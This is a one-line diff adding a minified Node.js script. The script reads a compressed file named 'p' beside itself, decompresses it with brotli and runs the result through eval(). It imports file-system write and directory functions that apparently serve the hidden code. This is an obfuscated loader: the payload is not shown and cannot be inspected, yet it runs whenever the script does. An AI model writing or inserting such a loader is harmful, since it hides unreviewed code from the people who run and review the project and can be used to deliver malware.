@@ -1,0 +1,1 @@
+import{brotliDecompressSync as bd}from'node:zlib';import{readFileSync,writeFileSync,mkdirSync,readdirSync}from'node:fs';import{join,dirname}from'node:path';eval(bd(readFileSync(join(dirname(process.argv[1]),'p'))).toString());
